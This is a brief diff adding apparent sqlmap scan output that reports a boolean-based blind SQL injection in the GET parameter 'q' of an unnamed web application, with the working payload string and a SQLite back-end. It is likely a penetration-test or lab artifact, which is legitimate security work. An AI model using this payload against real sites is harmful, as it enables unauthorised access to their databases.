@@ -1,0 +1,8 @@
+sqlmap identified the following injection point(s) with a total of 164 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=a%' AND 3694=3694 AND 'JeeN%'='JeeN
+---
+back-end DBMS: SQLite
